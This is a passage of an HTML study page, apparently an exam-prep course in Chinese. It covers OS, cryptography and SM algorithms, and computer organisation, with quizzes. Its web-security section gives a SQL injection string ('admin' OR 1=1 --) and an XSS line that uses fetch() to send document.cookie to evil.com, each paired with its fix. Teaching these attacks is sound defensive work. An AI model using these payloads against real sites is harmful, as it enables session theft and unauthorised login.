+            <button class="q-opt" data-val="A">A. 15</button>
+            <button class="q-opt" data-val="B">B. 20</button>
+            <button class="q-opt" data-val="C">C. 16</button>
+            <button class="q-opt" data-val="D">D. 12</button>
+          </div>
+          <div class="q-exp"><strong>解析：选 C。</strong>套公式 <code>R<sub>min</sub> = m×(k-1)+1 = 5×(4-1)+1 = 16</code>（15 个时每人拿 3 个全卡死，第 16 个保证至少 1 人凑齐 4 个释放！）。</div>
+        </div>
+        <div class="q-item" data-qid="c3q2" data-ans="A">
+          <div class="q-stem">2. 下列进程间通信（IPC）方式中，数据传输速度最快的是？</div>
+          <div class="q-opts">
+            <button class="q-opt" data-val="A">A. 共享内存（Shared Memory）</button>
+            <button class="q-opt" data-val="B">B. 匿名管道（Pipe）</button>
+            <button class="q-opt" data-val="C">C. 消息队列</button>
+            <button class="q-opt" data-val="D">D. Socket 套接字</button>
+          </div>
+          <div class="q-exp"><strong>解析：选 A。</strong>共享内存让多个进程直接映射同一块物理内存，零内核拷贝，速度最快（但需搭配信号量/锁做同步）。</div>
+        </div>
+        <div class="q-item" data-qid="c3q3" data-ans="D">
+          <div class="q-stem">3. 关于页面置换算法与 Belady 异常（分配更多物理帧，缺页率反而上升），下列说法正确的是？</div>
+          <div class="q-opts">
+            <button class="q-opt" data-val="A">A. LRU 算法存在 Belady 异常</button>
+            <button class="q-opt" data-val="B">B. OPT 算法在实际操作系统中应用最广泛</button>
+            <button class="q-opt" data-val="C">C. 发生抖动（颠簸）时应该继续增加并发进程数</button>
+            <button class="q-opt" data-val="D">D. FIFO 算法可能出现 Belady 异常，而 LRU 与 OPT 不会</button>
+          </div>
+          <div class="q-exp"><strong>解析：选 D。</strong>LRU/OPT 属于堆栈类算法，无 Belady 异常；OPT 需预知未来无法直接实现（B错）；抖动是因为内存帧太少，应减少并发度或扩容内存（C错）。</div>
+        </div>
+        <div class="q-item" data-qid="c3q4" data-ans="B">
+          <div class="q-stem">4. 在 UNIX 混合索引文件系统中，磁盘块大小 4KB，每个块号占 4B，某文件 inode 含 10 个直接块和 1 个一级间接索引块，该文件最大约为？</div>
+          <div class="q-opts">
+            <button class="q-opt" data-val="A">A. 44 KB</button>
+            <button class="q-opt" data-val="B">B. 4 MB + 40 KB</button>
+            <button class="q-opt" data-val="C">C. 4 GB + 40 KB</button>
+            <button class="q-opt" data-val="D">D. 16 MB</button>
+          </div>
+          <div class="q-exp"><strong>解析：选 B。</strong>1 个间接索引块可放 <code>4KB / 4B = 1024</code> 个块号 → 指向 <code>1024 × 4KB = 4MB</code>；加上 10 个直接块 <code>40KB</code> = <code>4MB + 40KB</code>。</div>
+        </div>
+      </div>
+    </section>
+
+    <!-- ======================== LESSON 4: SECURITY & GUOMI ======================== -->
+    <section class="lesson" id="lesson-4">
+      <div class="lesson-header" style="border-left-color:var(--crimson)">
+        <div>
+          <h2>第 4 课：信息安全与密码学深度精讲（加密/签名、国密与 Web 攻防代码）</h2>
+          <span class="lesson-sub">外汇交易中心 003 岗（信息安全 + 密码1452）绝对核心必考！</span>
+        </div>
+        <button class="done-btn" data-lesson="lesson-4" onclick="toggleLesson('lesson-4')">标记学完</button>
+      </div>
+
+      <h3 id="c4-crypto">4.1 一张 SVG 永远分清「非对称加密」vs「数字签名」（再也不弄反公私钥！）</h3>
+      <div class="svg-wrap">
+        <svg viewBox="0 0 760 205" width="740" xmlns="http://www.w3.org/2000/svg" font-family="-apple-system,PingFang SC,Microsoft YaHei,sans-serif">
+          <!-- Left: Encryption -->
+          <rect x="10" y="12" width="360" height="182" rx="10" fill="#eff6ff" stroke="#2563eb" stroke-width="1.6"/>
+          <text x="190" y="36" text-anchor="middle" font-size="13" font-weight="700" fill="#1e40af">🔒 场景 A：加密通信（保机密性，防偷看）</text>
+          <rect x="26" y="54" width="142" height="58" rx="7" fill="#fff" stroke="#60a5fa"/>
+          <text x="97" y="76" text-anchor="middle" font-size="11.5" font-weight="700" fill="#1e3a8a">发送方 A</text>
+          <text x="97" y="96" text-anchor="middle" font-size="11" fill="#dc2626" font-weight="700">用【B 的公钥】加密</text>
+          <rect x="212" y="54" width="142" height="58" rx="7" fill="#fff" stroke="#60a5fa"/>
+          <text x="283" y="76" text-anchor="middle" font-size="11.5" font-weight="700" fill="#1e3a8a">接收方 B</text>
+          <text x="283" y="96" text-anchor="middle" font-size="11" fill="#047857" font-weight="700">用【B 的私钥】解密</text>
+          <text x="190" y="88" text-anchor="middle" font-size="16" font-weight="700" fill="#2563eb">──→</text>
+          <text x="190" y="142" text-anchor="middle" font-size="11.5" fill="#1e293b">💡 为什么？只有 B 自己握着 B 的私钥！</text>
+          <text x="190" y="164" text-anchor="middle" font-size="11" fill="#475569">黑客即使半路截获密文，没有 B 的私钥也解不开！</text>
+
+          <!-- Right: Digital Signature -->
+          <rect x="390" y="12" width="360" height="182" rx="10" fill="#ecfdf5" stroke="#059669" stroke-width="1.6"/>
+          <text x="570" y="36" text-anchor="middle" font-size="13" font-weight="700" fill="#065f46">✍️ 场景 B：数字签名（保完整 + 防抵赖）</text>
+          <rect x="406" y="54" width="142" height="58" rx="7" fill="#fff" stroke="#34d399"/>
+          <text x="477" y="76" text-anchor="middle" font-size="11.5" font-weight="700" fill="#065f46">发送方 A</text>
+          <text x="477" y="96" text-anchor="middle" font-size="11" fill="#dc2626" font-weight="700">用【A 的私钥】签名</text>
+          <rect x="592" y="54" width="142" height="58" rx="7" fill="#fff" stroke="#34d399"/>
+          <text x="663" y="76" text-anchor="middle" font-size="11.5" font-weight="700" fill="#065f46">接收方 B</text>
+          <text x="663" y="96" text-anchor="middle" font-size="11" fill="#047857" font-weight="700">用【A 的公钥】验签</text>
+          <text x="570" y="88" text-anchor="middle" font-size="16" font-weight="700" fill="#059669">──→</text>
+          <text x="570" y="142" text-anchor="middle" font-size="11.5" fill="#1e293b">💡 为什么？只有 A 拥有 A 的私钥能签出来！</text>
+          <text x="570" y="164" text-anchor="middle" font-size="11" fill="#475569">先算哈希摘要(SM3/SHA256)再签名 → 改1字验签必败！</text>
+        </svg>
+        <div class="svg-caption">图 4-1：口诀 — 加密用“对方公钥”，签名用“自己私钥”！二者叠在一起（先对摘要用A私钥签名，再用对称密钥加密正文，再用B公钥加密对称密钥）就是“数字信封”！</div>
+      </div>
+
+      <h3 id="c4-gm">4.2 国密算法必背对照表（央行笔面试 100% 必考！）</h3>
+      <div class="table-wrap">
+        <table>
+          <thead><tr><th>国密算法</th><th>类型</th><th>位长 / 数学基础</th><th>替代的国际算法</th><th>核心金融用途</th></tr></thead>
+          <tbody>
+            <tr><td><strong>SM1</strong></td><td>对称分组（<strong>不公开</strong>）</td><td>128位（硬件芯片实现）</td><td>AES</td><td>金融 IC 卡、硬件密码机 HSM</td></tr>
+            <tr class="hl-row"><td><strong>SM2</strong></td><td><strong>非对称加密 / 数字签名</strong></td><td>256位（椭圆曲线 <strong>ECC</strong>）</td><td>RSA / ECDSA</td><td><strong>银行数字证书、交易报文签名、国密 TLS</strong></td></tr>
+            <tr class="hl-row"><td><strong>SM3</strong></td><td><strong>哈希摘要（单向散列）</strong></td><td>输出 <strong>256位</strong></td><td>SHA-256 / MD5</td><td><strong>报文防篡改完整性校验、密码加盐存储</strong></td></tr>
+            <tr class="hl-row"><td><strong>SM4</strong></td><td><strong>对称分组（公开）</strong></td><td>分组128位 / 密钥128位</td><td>AES-128</td><td><strong>敏感数据落盘加密、TLS 流量批量加密</strong></td></tr>
+            <tr><td><strong>SM9</strong></td><td>标识密码（IBC）</td><td>256位</td><td>无单一对标</td><td><strong>无需申请 CA 数字证书</strong>，直接用身份 ID 做公钥</td></tr>
+          </tbody>
+        </table>
+      </div>
+
+      <h3 id="c4-web">4.3 真实代码级看懂三大 Web 攻击（SQL 注入 / XSS / CSRF）与根治方法</h3>
+      <div class="grid-2">
+        <div class="code-block" style="margin:0">
+          <div class="code-head"><span>1. SQL 注入：漏洞代码 ❌ vs 预编译根治 ✅</span></div>
+<pre><span class="com">// ❌ 漏洞：直接拼接用户输入！</span>
+<span class="com">// 黑客输入 user = "admin' OR 1=1 --"</span>
+sql = <span class="str">"SELECT * FROM users WHERE name='"</span> + user + <span class="str">"' AND pwd='"</span> + pwd + <span class="str">"'"</span>;
+<span class="bad">// 拼完后密码校验被 -- 注释掉，无需密码直接登录管理员！</span>
+
+<span class="com">// ✅ 根治：PreparedStatement 参数化预编译查询</span>
+stmt = conn.prepareStatement(<span class="str">"SELECT * FROM users WHERE name=? AND pwd=?"</span>);
+stmt.setString(<span class="num">1</span>, user); <span class="ok">// SQL 语法树先定死，输入纯当数据值绝不当指令执行！</span></pre>
+        </div>
+        <div class="code-block" style="margin:0">
+          <div class="code-head"><span>2. XSS 与 CSRF：一秒分清区别与根治！</span></div>
+<pre><span class="com">// ❌ XSS（跨站脚本）：黑客往评论区塞恶意 JS，窃取受害者 Cookie</span>
+&lt;script&gt;fetch(<span class="str">"https://evil.com/?c="</span> + document.cookie)&lt;/script&gt;
+<span class="ok">// ✅ 根治：输出 HTML 实体转义 + Cookie 设 HttpOnly(禁JS读) + CSP</span>
+
+<span class="com">// ❌ CSRF（跨站请求伪造）：钓鱼页悄悄自动提交转账表单，浏览器自动带银行 Cookie！</span>
+&lt;form action=<span class="str">"https://bank.com/transfer"</span> method=<span class="str">"POST"</span>&gt;...&lt;/form&gt;
+<span class="ok">// ✅ 根治：请求带随机 Anti-CSRF Token + Cookie 设 SameSite=Strict/Lax</span></pre>
+        </div>
+      </div>
+
+      <h3 id="c4-dj">4.4 等保 2.0、密评与安全设备速判</h3>
+      <ul>
+        <li><strong>等保 2.0（GB/T 22239-2019）</strong>：定级 1~5 级，金融核心业务系统一般为<strong>三级（每年测评 1 次）</strong>或<strong>四级（每半年测评 1 次）</strong>；核心技术框架记 8 字：<strong>「一个中心（安全管理中心，系统/审计/安全三权分立）、三重防护（安全通信网络、安全区域边界、安全计算环境）」</strong>；金融三级以上系统还需每年开展<strong>密评</strong>（商用密码应用安全性评估）。</li>
+        <li><strong>安全设备 4 组必分清</strong>：① <strong>IDS（入侵检测，旁路镜像只报警不阻断）vs IPS（入侵防御，串联部署实时阻断）</strong>；② 传统防火墙（3~4层五元组）vs <strong>WAF（7层专防 SQLi/XSS/CC）</strong>；③ <strong>IPSec VPN（网络层，站点到站点机构专线）vs SSL VPN（应用/传输层，员工远程登录）</strong>；④ <strong>堡垒机</strong>（运维统一入口 + 录屏审计 4A）。</li>
+      </ul>
+
+      <!-- Lesson 4 Quiz -->
+      <div class="quiz-box">
+        <div class="quiz-box-title"><span>📝 第 4 课随堂自测（信息安全与国密）</span><span>4 题</span></div>
+        <div class="q-item" data-qid="c4q1" data-ans="B">
+          <div class="q-stem">1. 银行 A 向外汇交易中心发送一笔大额交易指令，为保证报文<strong>不可抵赖且未被篡改</strong>，A 应当使用什么对报文摘要进行数字签名？</div>
+          <div class="q-opts">
+            <button class="q-opt" data-val="A">A. 外汇交易中心的公钥</button>
+            <button class="q-opt" data-val="B">B. 银行 A 自己的私钥（交易中心用银行 A 的公钥验签）</button>
+            <button class="q-opt" data-val="C">C. 双方共享的 SM4 对称密钥</button>
+            <button class="q-opt" data-val="D">D. 银行 A 自己的公钥</button>
+          </div>
+          <div class="q-exp"><strong>解析：选 B。</strong>数字签名永远是「发送方用自己私钥签、接收方用发送方公钥验」；对称密钥双方都有，无法防止抵赖（C 错）。</div>
+        </div>
+        <div class="q-item" data-qid="c4q2" data-ans="C">
+          <div class="q-stem">2. 我国商用密码（国密）体系中，分别对应国际标准 RSA(非对称)、SHA-256(哈希)、AES(公开对称) 的算法组合是？</div>
+          <div class="q-opts">
+            <button class="q-opt" data-val="A">A. SM1、SM2、SM3</button>
+            <button class="q-opt" data-val="B">B. SM4、SM3、SM2</button>
+            <button class="q-opt" data-val="C">C. SM2、SM3、SM4</button>
+            <button class="q-opt" data-val="D">D. SM9、SM1、SM4</button>
+          </div>
+          <div class="q-exp"><strong>解析：选 C。</strong>口诀：SM2 椭圆非对称、SM3 摘要 256、SM4 公开对称快！</div>
+        </div>
+        <div class="q-item" data-qid="c4q3" data-ans="A">
+          <div class="q-stem">3. 为防止攻击者利用 XSS 漏洞通过 <code>document.cookie</code> 盗取用户会话凭证，服务端下发 Cookie 时最应开启的属性是？</div>
+          <div class="q-opts">
+            <button class="q-opt" data-val="A">A. HttpOnly</button>
+            <button class="q-opt" data-val="B">B. Max-Age</button>
+            <button class="q-opt" data-val="C">C. Path=/</button>
+            <button class="q-opt" data-val="D">D. Domain</button>
+          </div>
+          <div class="q-exp"><strong>解析：选 A。</strong><code>HttpOnly</code> 禁止浏览器前端 JavaScript 读取该 Cookie（防 XSS 盗 Cookie）；<code>SameSite</code> 用于防 CSRF；<code>Secure</code> 限制仅 HTTPS 发送。</div>
+        </div>
+        <div class="q-item" data-qid="c4q4" data-ans="D">
+          <div class="q-stem">4. 关于入侵检测系统（IDS）与入侵防御系统（IPS）的区别，下列说法正确的是？</div>
+          <div class="q-opts">
+            <button class="q-opt" data-val="A">A. IDS 串联部署在主链路中，会直接丢弃恶意数据包</button>
+            <button class="q-opt" data-val="B">B. IPS 旁路部署，只负责记日志和发邮件告警</button>
+            <button class="q-opt" data-val="C">C. IDS 和 IPS 均工作在物理层</button>
+            <button class="q-opt" data-val="D">D. IDS 多为旁路镜像监测告警不阻断流量；IPS 串联在主链路中可实时拦截阻断攻击</button>
+          </div>
+          <div class="q-exp"><strong>解析：选 D。</strong>D 是 Detection（检测，旁路看戏报警），P 是 Prevention（防御，串联拦截）。</div>
+        </div>
+      </div>
+    </section>
+
+    <!-- ======================== LESSON 5: COMPUTER ORGANIZATION ======================== -->
+    <section class="lesson" id="lesson-5">
+      <div class="lesson-header">
+        <div>
+          <h2>第 5 课：计算机组成原理深度精讲（补码、IEEE754、Cache、RAID 与流水线）</h2>
+          <span class="lesson-sub">抓牢高频必考计算与概念，性价比拉满！</span>
+        </div>
+        <button class="done-btn" data-lesson="lesson-5" onclick="toggleLesson('lesson-5')">标记学完</button>
+      </div>
+
+      <h3 id="c5-code">5.1 钟表秒懂「补码」为什么存在 + 双符号位溢出 + IEEE 754 手算</h3>
+      <div class="box box-analogy">
+        <div class="box-title">⏰ 1 分钟彻底悟透：计算机为什么要发明那么绕的「补码」？</div>
+        <p style="margin-bottom:0">看家里挂钟（模 12）：现在 10 点，想调回 7 点（<code>10 - 3 = 7</code>）。你可以逆时针倒拨 3 格，也可以<strong>顺时针正拨 9 格</strong>（<code>10 + 9 = 19 ≡ 7 (mod 12)</code>）！
+        <br>👉 <strong><code>-3</code> 在模 12 下的“补数”就是 <code>+9</code>！</strong> 计算机里 8 位二进制模是 256，用<strong>补码</strong>存负数后，CPU 里<strong>根本不用造减法器，所有减法统统当成加法算</strong>，而且还顺手消灭了原码里 <code>+0</code> 和 <code>-0</code> 两个 0 的尴尬，多出来一个编码 <code>1000 0000</code> 正好表示 <strong><code>-128</code></strong>！（8 位补码范围：<strong><code>-128 ~ +127</code></strong>）。</p>
+      </div>
+      <ul>
+        <li><strong>补码速算口诀（求负数补码）</strong>：原码数值位从右往左找第 1 个 <code>1</code>，它及右边全不变，它左边（除符号位外）全部 0/1 取反！</li>
+        <li><strong>双符号位法判溢出（秒杀考点！）</strong>：用 2 位做符号位（<code>00</code>=正，<code>11</code>=负）；两数相加后，只要双符号位变成 <strong><code>01</code>（正溢出）</strong> 或 <strong><code>10</code>（负溢出）</strong>（即两符号位不同），立刻判定溢出！</li>
+        <li><strong>IEEE 754 单精度（32位 = <code>1位符号S + 8位阶码E(偏置127) + 23位尾数M</code>）手算 <code>-6.5</code></strong>：
+          <br>① 符号位：负数 → <code>S = <strong>1</strong></code>；
+          <br>② 转二进制：<code>6 = 110</code>，<code>0.5 = 0.1</code> → <code>6.5 = (110.1)<sub>2</sub></code>；
+          <br>③ 规格化为 <code>1.xxx × 2<sup>e</sup></code>：<code>(110.1)<sub>2</sub> = 1.101 × 2<sup><strong>2</strong></sup></code>；
+          <br>④ 阶码加偏置 127：<code>E = 2 + 127 = 129 = (<strong>1000 0001</strong>)<sub>2</sub></code>；尾数省去前导 1 补 0：<code>M = <strong>101000...0</strong></code>（23位）→ 拼成十六进制 <code>0xC0D00000</code>！
+        </li>
+      </ul>
+
+      <h3 id="c5-cache">5.2 Cache 地址位拆分手算 &amp; SVG 图解 RAID 0/1/5/6/10</h3>
+      <div class="box box-key">
+        <div class="box-title">🧮 Cache 组相联地址拆分 3 步手算演示（软考/央行高频！）</div>
+        <p style="margin-bottom:0"><strong>题目</strong>：主存容量 <strong>1 MB（20位地址）</strong>，Cache 大小 <strong>16 KB</strong>，每块大小 <strong>64 B</strong>，采用 <strong>4 路组相联</strong>，求主存地址中 <code>[Tag | 组号 | 块内偏移]</code> 各占几位？
+        <br>1. <strong>块内偏移</strong>：块大小 <code>64 B = 2<sup>6</sup> B</code> → 占 <strong>6 位</strong>；
+        <br>2. <strong>组号</strong>：Cache 总行数 = <code>16 KB / 64 B = 256 行</code>；4 路组相联即每 4 行一组 → 总组数 = <code>256 / 4 = 64 组 = 2<sup>6</sup></code> → 组号占 <strong>6 位</strong>；
+        <br>3. <strong>Tag 标记位</strong>：总地址 20 位减去前两者 = <code>20 - 6 - 6 = <strong>8 位</strong></code>！
+        <br><small>（若为<strong>直接映射</strong>，把“组数”换成“Cache总行数 256 = 2<sup>8</sup>”即占 8 位；若为<strong>全相联</strong>，无行号/组号位，Tag 直接占 20-6=14 位！）</small></p>
+      </div>
+
+      <div class="svg-wrap">
+        <svg viewBox="0 0 760 170" width="740" xmlns="http://www.w3.org/2000/svg" font-family="-apple-system,PingFang SC,Microsoft YaHei,sans-serif">
+          <!-- RAID 0 -->
+          <rect x="8" y="12" width="138" height="146" rx="8" fill="#fef2f2" stroke="#dc2626"/>
+          <text x="77" y="34" text-anchor="middle" font-size="12.5" font-weight="700" fill="#991b1b">RAID 0 (条带)</text>
+          <rect x="20" y="44" width="52" height="46" rx="4" fill="#fff" stroke="#fca5a5"/><text x="46" y="64" text-anchor="middle" font-size="11">A1</text><text x="46" y="81" text-anchor="middle" font-size="11">A3</text>
+          <rect x="82" y="44" width="52" height="46" rx="4" fill="#fff" stroke="#fca5a5"/><text x="108" y="64" text-anchor="middle" font-size="11">A2</text><text x="108" y="81" text-anchor="middle" font-size="11">A4</text>
+          <text x="77" y="114" text-anchor="middle" font-size="11" font-weight="700">利用: 100%</text>
+          <text x="77" y="132" text-anchor="middle" font-size="11" fill="#dc2626" font-weight="700">容错: 0 盘!</text>
+          <text x="77" y="149" text-anchor="middle" font-size="10" fill="#64748b">≥2盘 · 禁用于金融</text>
+
+          <!-- RAID 1 -->
+          <rect x="158" y="12" width="138" height="146" rx="8" fill="#eff6ff" stroke="#2563eb"/>
+          <text x="227" y="34" text-anchor="middle" font-size="12.5" font-weight="700" fill="#1e40af">RAID 1 (镜像)</text>
+          <rect x="170" y="44" width="52" height="46" rx="4" fill="#fff" stroke="#93c5fd"/><text x="196" y="64" text-anchor="middle" font-size="11">A1</text><text x="196" y="81" text-anchor="middle" font-size="11">A2</text>
+          <rect x="232" y="44" width="52" height="46" rx="4" fill="#dbeafe" stroke="#93c5fd"/><text x="258" y="64" text-anchor="middle" font-size="11">A1</text><text x="258" y="81" text-anchor="middle" font-size="11">A2</text>
+          <text x="227" y="114" text-anchor="middle" font-size="11" font-weight="700">利用: 50%</text>
+          <text x="227" y="132" text-anchor="middle" font-size="11" fill="#047857" font-weight="700">每对容错: 1 盘</text>
+          <text x="227" y="149" text-anchor="middle" font-size="10" fill="#64748b">≥2盘 · 成本高</text>
+
+          <!-- RAID 5 -->
+          <rect x="308" y="12" width="142" height="146" rx="8" fill="#fffbeb" stroke="#d97706"/>
+          <text x="379" y="34" text-anchor="middle" font-size="12.5" font-weight="700" fill="#92400e">RAID 5 (单校验)</text>
+          <rect x="318" y="44" width="38" height="46" rx="4" fill="#fff" stroke="#fcd34d"/><text x="337" y="64" text-anchor="middle" font-size="10.5">A1</text><text x="337" y="81" text-anchor="middle" font-size="10.5" fill="#d97706">P2</text>
+          <rect x="360" y="44" width="38" height="46" rx="4" fill="#fff" stroke="#fcd34d"/><text x="379" y="64" text-anchor="middle" font-size="10.5">A2</text><text x="379" y="81" text-anchor="middle" font-size="10.5">B1</text>
+          <rect x="402" y="44" width="38" height="46" rx="4" fill="#fef3c7" stroke="#fcd34d"/><text x="421" y="64" text-anchor="middle" font-size="10.5" fill="#d97706">P1</text><text x="421" y="81" text-anchor="middle" font-size="10.5">B2</text>
+          <text x="379" y="114" text-anchor="middle" font-size="11" font-weight="700">利用: (N-1)/N</text>
+          <text x="379" y="132" text-anchor="middle" font-size="11" fill="#047857" font-weight="700">容错: 1 盘</text>
+          <text x="379" y="149" text-anchor="middle" font-size="10" fill="#64748b">≥3盘 · 性价比高</text>
+
+          <!-- RAID 6 -->
+          <rect x="462" y="12" width="140" height="146" rx="8" fill="#f5f3ff" stroke="#7c3aed"/>
+          <text x="532" y="34" text-anchor="middle" font-size="12.5" font-weight="700" fill="#5b21b6">RAID 6 (双校验)</text>
+          <rect x="474" y="44" width="54" height="46" rx="4" fill="#fff" stroke="#c4b5fd"/><text x="501" y="71" text-anchor="middle" font-size="10.5">数据盘</text>
+          <rect x="536" y="44" width="54" height="46" rx="4" fill="#ede9fe" stroke="#c4b5fd"/><text x="563" y="64" text-anchor="middle" font-size="10" fill="#6d28d9">校验P</text><text x="563" y="81" text-anchor="middle" font-size="10" fill="#6d28d9">校验Q</text>
+          <text x="532" y="114" text-anchor="middle" font-size="11" font-weight="700">利用: (N-2)/N</text>
+          <text x="532" y="132" text-anchor="middle" font-size="11" fill="#047857" font-weight="700">容错: 任意 2 盘</text>
+          <text x="532" y="149" text-anchor="middle" font-size="10" fill="#64748b">≥4盘 · 大容量归档</text>
+
+          <!-- RAID 10 -->
+          <rect x="614" y="12" width="138" height="146" rx="8" fill="#ecfdf5" stroke="#059669" stroke-width="2"/>
+          <text x="683" y="34" text-anchor="middle" font-size="12.5" font-weight="700" fill="#065f46">RAID 10 (1+0)</text>
+          <rect x="626" y="44" width="52" height="46" rx="4" fill="#fff" stroke="#6ee7b7"/><text x="652" y="64" text-anchor="middle" font-size="10">镜像组1</text><text x="652" y="80" text-anchor="middle" font-size="10">A1|A1</text>
+          <rect x="688" y="44" width="52" height="46" rx="4" fill="#fff" stroke="#6ee7b7"/><text x="714" y="64" text-anchor="middle" font-size="10">镜像组2</text><text x="714" y="80" text-anchor="middle" font-size="10">A2|A2</text>
+          <text x="683" y="114" text-anchor="middle" font-size="11" font-weight="700">利用: 50%</text>
+          <text x="683" y="132" text-anchor="middle" font-size="11" fill="#047857" font-weight="700">高I/O + 高安全</text>
+          <text x="683" y="149" text-anchor="middle" font-size="10" font-weight="700" fill="#065f46">≥4盘 · 金融DB首选</text>
+        </svg>
+        <div class="svg-caption">图 5-1：RAID 磁盘阵列核心对比（考试直接问最少盘数、利用率、容错盘数！）</div>
+      </div>
+
+      <h3 id="c5-pipe">5.3 指令流水线手算与 DMA 周期窃取</h3>
+      <ul>
+        <li><strong>流水线公式实战</strong>：一条指令分取指(2ns)、译码(3ns)、执行(4ns)、写回(2ns) 4 段。执行 100 条指令需要多久？
+          <br>👉 <strong>流水线时钟周期由最慢的一段决定</strong>：<code>Δt = max(2, 3, 4, 2) = <strong>4 ns</strong></code>！
+          <br>👉 总耗时 = 第 1 条指令完整通过时间 + 剩余 99 条每拍产出 1 条 = <code>(2+3+4+2) + (100-1)×4 = 11 + 396 = <strong>407 ns</strong></code>（非流水线需 <code>11×100 = 1100 ns</code>，加速比 ≈ 2.7 倍！）。</li>
+        <li><strong>中断方式 vs DMA 方式</strong>：中断方式是每传 1 字节就打断 CPU 一次，由 CPU 亲自搬数据；<strong>DMA（直接存储器访问）</strong>只在开头由 CPU 告诉 DMA 控制器“起始地址+长度”，之后<strong>DMA 直接占用总线（周期窃取）把整块 4KB 数据搬完进内存，全部搬完才给 CPU 发 1 次中断！</strong></li>
+      </ul>
+
+      <!-- Lesson 5 Quiz -->
+      <div class="quiz-box">
+        <div class="quiz-box-title"><span>📝 第 5 课随堂自测（计算机组成原理）</span><span>4 题</span></div>
+        <div class="q-item" data-qid="c5q1" data-ans="A">
+          <div class="q-stem">1. 8 位二进制补码能表示的带符号整数范围是？</div>
+          <div class="q-opts">
+            <button class="q-opt" data-val="A">A. -128 ~ +127</button>
+            <button class="q-opt" data-val="B">B. -127 ~ +127</button>
+            <button class="q-opt" data-val="C">C. -128 ~ +128</button>
+            <button class="q-opt" data-val="D">D. 0 ~ 255</button>
+          </div>
+          <div class="q-exp"><strong>解析：选 A。</strong>原码/反码因为有 +0 和 -0，范围是 -127~+127；补码 0 编码唯一，<code>1000 0000</code> 用来表示 <code>-128</code>，故为 <code>-128 ~ +127</code>。</div>
+        </div>
+        <div class="q-item" data-qid="c5q2" data-ans="C">
+          <div class="q-stem">2. 用 5 块 2TB 硬盘组成 RAID 5 阵列，其实际可用总容量与最大容错盘数分别是？</div>
+          <div class="q-opts">
+            <button class="q-opt" data-val="A">A. 10TB，0 块</button>
+            <button class="q-opt" data-val="B">B. 6TB，2 块</button>
+            <button class="q-opt" data-val="C">C. 8TB，1 块</button>
+            <button class="q-opt" data-val="D">D. 5TB，2 块</button>
+          </div>
+          <div class="q-exp"><strong>解析：选 C。</strong>RAID 5 利用率为 <code>(N-1)/N = 4/5</code>，可用容量 = <code>4 × 2TB = 8TB</code>，最多容忍 1 块盘损坏。</div>
+        </div>
+        <div class="q-item" data-qid="c5q3" data-ans="B">
+          <div class="q-stem">3. Cache 的三种映射方式中，硬件电路最简单但冲突率最高的是？空间利用率最高但查找硬件最昂贵的是？</div>
+          <div class="q-opts">
+            <button class="q-opt" data-val="A">A. 全相联映射；直接映射</button>
+            <button class="q-opt" data-val="B">B. 直接映射；全相联映射</button>
+            <button class="q-opt" data-val="C">C. 组相联映射；直接映射</button>
+            <button class="q-opt" data-val="D">D. 直接映射；组相联映射</button>
+          </div>
+          <div class="q-exp"><strong>解析：选 B。</strong>直接映射每个主存块只有 1 个固定坑位（极易撞车冲突）；全相联随便放任意空位（需并行全比较，电路极贵）；组相联折中。</div>
+        </div>
+        <div class="q-item" data-qid="c5q4" data-ans="D">
+          <div class="q-stem">4. 下列关于 RISC 与 CISC 指令集特点的描述，正确的是？</div>
+          <div class="q-opts">
+            <button class="q-opt" data-val="A">A. RISC 指令数量庞大、指令字长不等，主要采用微程序控制</button>
+            <button class="q-opt" data-val="B">B. CISC 只有 Load/Store 指令才能访问主存</button>
+            <button class="q-opt" data-val="C">C. RISC 不利于指令流水线优化</button>
+            <button class="q-opt" data-val="D">D. RISC 指令定长、精简、硬布线控制、通用寄存器多、只有 Load/Store 访存，极利于流水线</button>
+          </div>
+          <div class="q-exp"><strong>解析：选 D。</strong>RISC（如 ARM / 华为鲲鹏）= 精简定长 + 硬布线 + Load/Store 访存 + 极适合流水线；A/C 是 CISC（x86）的特征。</div>
+        </div>
+      </div>
+    </section>
+
+    <!-- ======================== FINAL 15-Q CS EXAM ======================== -->
+    <section class="lesson" id="final-exam">
+      <div class="lesson-header" style="border-left-color:var(--emerald)">
+        <div>
+          <h2>🎯 压轴：15 题「计算机核心基础五科联考」仿真测验</h2>
+          <span class="lesson-sub">每科精选 3 道高频真题风格题 · 目标答对 ≥ 12 题即宣告基础盘稳了！</span>
+        </div>
+        <button class="done-btn" type="button" onclick="resetFinalExam()">🔄 重做联考</button>
+      </div>
+
+      <div class="box box-good" id="fe-bar">
+        <strong>联考进度：</strong>已答 <span id="fe-done">0</span> / 15 题 · 答对 <span id="fe-right">0</span> 题
+      </div>
+
+      <div class="quiz-box" style="margin-top:12px">
+        <div class="q-item final-q" data-qid="f1" data-ans="B">
+          <div class="q-stem">1. （计网）需要将 <code>192.168.1.0/24</code> 划分为 6 个子网，每个子网至少容纳 25 台主机，应选用的子网掩码是？</div>
+          <div class="q-opts">
+            <button class="q-opt" data-val="A">A. 255.255.255.192 (/26)</button>
+            <button class="q-opt" data-val="B">B. 255.255.255.224 (/27)</button>
+            <button class="q-opt" data-val="C">C. 255.255.255.240 (/28)</button>
+            <button class="q-opt" data-val="D">D. 255.255.255.128 (/25)</button>
+          </div>
+          <div class="q-exp"><strong>解析：选 B。</strong>需 6 个子网 → 借 3 位（2³=8 ≥ 6）→ <code>/27</code>（掩码 <code>.224</code>），剩余主机位 5 位 → 可用 <code>2<sup>5</sup>-2 = 30 ≥ 25</code> 台，完美匹配！</div>
+        </div>
+        <div class="q-item final-q" data-qid="f2" data-ans="A">
+          <div class="q-stem">2. （计网）服务器通过 <code>netstat</code> 查看到海量连接停留在 <code>CLOSE_WAIT</code> 状态，最常见的根本原因是？</div>
+          <div class="q-opts">
+            <button class="q-opt" data-val="A">A. 服务端程序代码存在 Bug，收到对方 FIN 后未及时调用 close() 关闭 Socket</button>
+            <button class="q-opt" data-val="B">B. 遭受了 SYN Flood 半连接攻击</button>
+            <button class="q-opt" data-val="C">C. 2MSL 等待时间过长</button>
+            <button class="q-opt" data-val="D">D. DNS 域名解析失败</button>
+          </div>
+          <div class="q-exp"><strong>解析：选 A。</strong><code>CLOSE_WAIT</code> 是被动关闭方收到 FIN 回复 ACK 后等待本地应用调用 <code>close()</code> 时的状态，大量堆积必查代码连接泄漏！SYN Flood 堆积的是 <code>SYN_RCVD</code>；2MSL 对应的是 <code>TIME_WAIT</code>。</div>
+        </div>
+        <div class="q-item final-q" data-qid="f3" data-ans="C">
+          <div class="q-stem">3. （计网）HTTP/3.0 彻底解决 TCP 层队头阻塞、实现 0-RTT/1-RTT 快速建连和切换网络不掉线的底层协议是？</div>
+          <div class="q-opts">
